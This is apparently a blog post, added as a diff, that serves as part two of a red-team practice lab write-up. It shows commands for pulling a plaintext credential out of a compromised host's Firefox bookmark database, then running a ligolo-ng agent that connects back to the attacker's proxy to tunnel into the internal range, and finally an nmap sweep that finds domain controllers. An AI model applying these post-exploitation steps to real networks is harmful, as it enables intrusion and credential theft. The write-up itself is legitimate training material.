@@ -1,0 +1,110 @@
+---
+title: "From a Firefox bookmark to the CRTA lab's internal network (Part 2)"
+description: "Querying Firefox's places.sqlite for a child-domain credential, tunneling into 192.168.98.0/24 with ligolo-ng, and finding four internal hosts through the tunnel."
+category: Lab Notes
+tags: ["crta", "pivoting", "ligolo-ng", "firefox", "internal-recon", "lab-writeup"]
+draft: false
+date: "2027-01-01"
+---
+
+> Lab scope: this writeup documents the second part of a CRTA red team practice lab. Every host, account, credential, and IP range below is a lab artifact.
+
+[Part 1](/blog/crta-lab-part-1-newsletter-command-injection) ended with an SSH login as `privilege` on the web host. The account was in the `sudo` group, but I did not have a usable sudo password, and most of what came next did not need root anyway. I ran a short identity and network check:
+
+```bash
+sshpass -p 'Admin@962' ssh -o StrictHostKeyChecking=no privilege@192.168.80.10 'id; hostname; ip -brief a; uname -a'
+```
+
+```text
+uid=1001(privilege) gid=1001(privilege) groups=1001(privilege),27(sudo)
+ubuntu-virtual-machine
+lo               UNKNOWN        127.0.0.1/8 ::1/128
+ens34            UNKNOWN        192.168.98.15/24
+ens32            UP             192.168.80.10/24
+Linux ubuntu-virtual-machine 5.15.0-67-generic #74~20.04.1-Ubuntu SMP Wed Feb 22 14:52:34 UTC 2023 x86_64 x86_64 x86_64 GNU/Linux
+```
+
+## The web host sits on two networks
+
+`ens32` carried the external address `192.168.80.10/24`. `ens34` had `192.168.98.15/24`, which put the same machine inside the internal range. My VPN address was `10.10.200.93`, and the internal range was not routed from there. The web host was the only box I had found that could talk to both sides.
+
+I went through the home directory over SSH. Most of it was a stock Ubuntu desktop profile. The interesting file was `~/.mozilla/firefox/b2rri1qd.default-release/places.sqlite`, the Firefox bookmark database.
+
+## A credential in the bookmarks
+
+I queried the SQLite database over SSH. The query joins bookmarks to places so the title and URL come back together:
+
+```sql
+select b.id, b.title, p.url
+from moz_bookmarks b
+join moz_places p on p.id = b.fk
+where b.type = 1
+  and p.url like "http%"
+  and p.url not like "%mozilla%"
+  and p.url not like "%ubuntu%";
+```
+
+The output had two rows:
+
+```text
+16|Debian (Ubuntu is based on Debian)|http://www.debian.org/
+18|http://192.168.98.30/admin/index.php?user=john@child.warfare.corp&pass=User1@#$%6|http://192.168.98.30/admin/index.php?user=john@child.warfare.corp&pass=User1@#$%6
+```
+
+The second row was a bookmarked admin panel on the internal network with the username and password still in the query string. The bookmark title held the full string too, so the `#` in the password did not hide the rest of it. That row gave me an internal host (`192.168.98.30`), a child-domain username (`john@child.warfare.corp`), and the password (`User1@#$%6`). The password had shell characters in it, so I quoted it in single quotes whenever I passed it to a tool.
+
+![Firefox bookmark row with an internal admin URL and credentials in the query string](/images/blog/crta-part2/13_firefox_bookmarks.png)
+
+## Tunneling into 192.168.98.0/24
+
+SSH local forwarding would have handled one service on one host. I wanted SMB, RPC, LDAP, and Kerberos across several internal machines, so a network tunnel was more practical. I used ligolo-ng 0.4.3. Its agent runs on the compromised host and connects out to the proxy on my machine, which creates a TUN interface on my side.
+
+I started the proxy on `10.10.200.93`:
+
+```bash
+./proxy -selfcert -laddr 0.0.0.0:11601
+```
+
+I uploaded the agent to the web host as `/tmp/crta_agent` and started it as `privilege`:
+
+```bash
+nohup /tmp/crta_agent -connect 10.10.200.93:11601 -ignore-cert >/tmp/crta_agent.log 2>&1 &
+```
+
+The agent does not need root on the target because it only opens an outbound TCP connection. On my side, the proxy needed a TUN interface and a route. I used a privileged helper container to create the `ligolo` interface and add the route, then made the device accessible to my normal user. The first agent connection joined and then dropped with `connection reset by peer`. I restarted the agent, selected the new session in the proxy console, and ran `start`.
+
+![Ligolo agent running on the web host as privilege](/images/blog/crta-part2/14_ligolo_agent.png)
+
+The proxy log, interface, route, and a ping check:
+
+```bash
+tmux capture-pane -pt ligolo -J | grep -E 'Agent joined|Specify a session|Starting tunnel' | tail -n 5
+ip -br link show ligolo
+ip route | grep 192.168.98
+ping -c 2 192.168.98.2
+```
+
+The proxy showed the agent joined and the tunnel started. `ligolo` was up, `192.168.98.0/24` was routed through it, and both pings to `192.168.98.2` got replies in 716 ms and 651 ms. Every packet had to cross the web host and the tunnel, which explains the latency.
+
+![Ligolo tunnel up with a route to the internal range and replies from DC01](/images/blog/crta-part2/15_ligolo_tunnel.png)
+
+## Four live hosts
+
+With the route in place, I ran a ping sweep through the tunnel:
+
+```bash
+nmap -sn -n 192.168.98.0/24
+```
+
+It took 31.93 seconds and found four addresses:
+
+| Host | Identity |
+|---|---|
+| `192.168.98.2` | DC01, the parent domain controller for `warfare.corp` |
+| `192.168.98.15` | The web host's internal interface |
+| `192.168.98.30` | MGMT, a management server in `child.warfare.corp` |
+| `192.168.98.120` | CDC, the child domain controller for `child.warfare.corp` |
+
+![Nmap ping sweep of the internal range through the tunnel](/images/blog/crta-part2/16_internal_ping_sweep.png)
+
+The bookmark pointed at `192.168.98.30`. Part 3 picks up with that `john` credential and which of the four hosts accepted it.
